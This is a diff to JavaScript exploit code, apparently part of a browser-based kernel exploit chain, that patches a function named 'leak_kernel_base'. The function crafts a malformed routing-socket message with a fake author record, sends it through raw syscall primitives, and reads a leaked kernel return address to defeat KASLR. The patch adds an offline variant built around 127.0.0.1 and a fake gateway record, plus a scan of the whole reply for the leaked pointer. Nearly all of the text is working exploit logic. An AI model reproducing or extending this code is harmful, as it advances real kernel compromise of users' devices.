@@ -1213,13 +1213,23 @@ async function start_relapse() {
 
         function leak_kernel_base() {
             const DST_LEN = 88;
-            const AUTHOR = 152 + sockaddr_len(DST_LEN);
-            const MSG_LEN = AUTHOR + 256;
             const AUTHOR_INDEX = 6;
             const RET_SLOT = 184;
 
+            // Fully offline fallback, modeled on ufm42's wobkot fix (a1d5b0a):
+            // when no interface has an address, send a real 16-byte sockaddr_in
+            // for 127.0.0.1 plus a fake gateway record (rtm_addrs = RTA_DST |
+            // RTA_GATEWAY | RTA_AUTHOR = 0x43) instead of the interface-address
+            // record, so the kernel's route handling stays on a path that works
+            // without an active network.
             const dst = first_interface_address();
-            if (!dst) throw new Error("kaslr: no interface has an address");
+            const offline = dst === null;
+            if (offline) stage("kaslr: no interface address, trying offline routing shape");
+
+            const addr_off = 152;
+            const gw_off = addr_off + (offline ? 16 : 0);
+            const author_off = gw_off + (offline ? DST_LEN : sockaddr_len(DST_LEN));
+            const MSG_LEN = author_off + 256;
 
             const fd = sysnum(SYSCALL.socket, AF_ROUTE, SOCK_RAW, 0n);
             if (fd < 0n) throw new Error("kaslr: routing socket is gated");
@@ -1234,16 +1244,26 @@ async function start_relapse() {
             write8(msg + 1n, BigInt((MSG_LEN >> 8) & 0xff));
             write8(msg + 2n, 5n);
             write8(msg + 3n, 0x04n);
-            write32(msg + 12n, 0x41n);
+            write32(msg + 12n, offline ? 0x43n : 0x41n);
             write32(msg + 20n, 0x1234n);
-            write8(msg + 152n, BigInt(DST_LEN));
-            write8(msg + 153n, AF_INET);
-            write32(msg + 156n, BigInt(((dst[3] << 24) | (dst[2] << 16) | (dst[1] << 8) | dst[0]) >>> 0));
-            write8(msg + BigInt(AUTHOR), 255n);
-            write8(msg + BigInt(AUTHOR + 1), AF_INET6);
+
+            if (offline) {
+                write8(msg + BigInt(addr_off), 16n);               // sa_len
+                write8(msg + BigInt(addr_off + 1), AF_INET);       // sa_family
+                write16(msg + BigInt(addr_off + 2), 0n);           // sin_port
+                write32(msg + BigInt(addr_off + 4), 0x0100007fn);  // 127.0.0.1
+                write8(msg + BigInt(gw_off), BigInt(DST_LEN));     // fake gateway record
+                write8(msg + BigInt(gw_off + 1), AF_INET);
+            } else {
+                write8(msg + BigInt(addr_off), BigInt(DST_LEN));
+                write8(msg + BigInt(addr_off + 1), AF_INET);
+                write32(msg + BigInt(addr_off + 4), BigInt(((dst[3] << 24) | (dst[2] << 16) | (dst[1] << 8) | dst[0]) >>> 0));
+            }
+            write8(msg + BigInt(author_off), 255n);
+            write8(msg + BigInt(author_off + 1), AF_INET6);
 
             if (sysnum(SYSCALL.write, fd, msg, BigInt(MSG_LEN)) < 0n) {
-                throw new Error("kaslr: routing socket rejected the request");
+                throw new Error("kaslr: routing socket rejected the request" + (offline ? " (offline shape)" : ""));
             }
 
             const reply = alloc(4096);
@@ -1264,13 +1284,49 @@ async function start_relapse() {
                     cursor += sockaddr_len(Number(read8(reply + BigInt(cursor))));
                 }
             }
-            if (author === 0 || author + 200 > Number(len)) {
-                throw new Error("kaslr: reply carries no author record");
+
+            function is_expected_ret(value) {
+                return (value >> 32n) === 0xffffffffn &&
+                    (value & 0xffffn) === (off.kaslr.retLow16 & 0xffffn);
             }
 
-            const ret = read64(reply + BigInt(author + RET_SLOT));
-            if ((ret >> 32n) !== 0xffffffffn || (ret & 0xffffn) !== (off.kaslr.retLow16 & 0xffffn)) {
-                throw new Error("kaslr: author+" + RET_SLOT + " = " + toHex(ret) + " is not the expected return address");
+            let ret = 0n;
+            let saw_ret = false;
+            if (author === 0 || author + 200 > Number(len)) {
+                if (!offline) throw new Error("kaslr: reply carries no author record");
+            } else {
+                ret = read64(reply + BigInt(author + RET_SLOT));
+                saw_ret = true;
+            }
+
+            if (!is_expected_ret(ret)) {
+                // Offline shape only: the kernel may place the leak at a
+                // different offset in the reply. Scan the whole reply and only
+                // accept it when exactly one value matches the strict
+                // kernel-address signature, so a wrong kbase can never be
+                // computed from an ambiguous match. The online path keeps its
+                // original fail-fast behavior.
+                if (!offline) {
+                    throw new Error("kaslr: author+" + RET_SLOT + " = " + toHex(ret) +
+                        " is not the expected return address");
+                }
+                let found = 0n, hits = 0;
+                for (let at = 0; at + 8 <= Number(len); at++) {
+                    const value = read32(reply + BigInt(at)) |
+                        (read32(reply + BigInt(at + 4)) << 32n);
+                    if (is_expected_ret(value)) {
+                        hits++; found = value;
+                        if (hits > 1) break;
+                    }
+                }
+                if (hits !== 1) {
+                    const detail = saw_ret ? "author+" + RET_SLOT + " = " + toHex(ret)
+                        : (author === 0 ? "the reply carries no author record" : "the reply is too short");
+                    throw new Error("kaslr: " + detail +
+                        " does not hold the expected return address (scan hits: " + hits + ")");
+                }
+                stage("kaslr: return address recovered by full-reply scan");
+                ret = found;
             }
 
             const retLow32 = ret & 0xffffffffn;
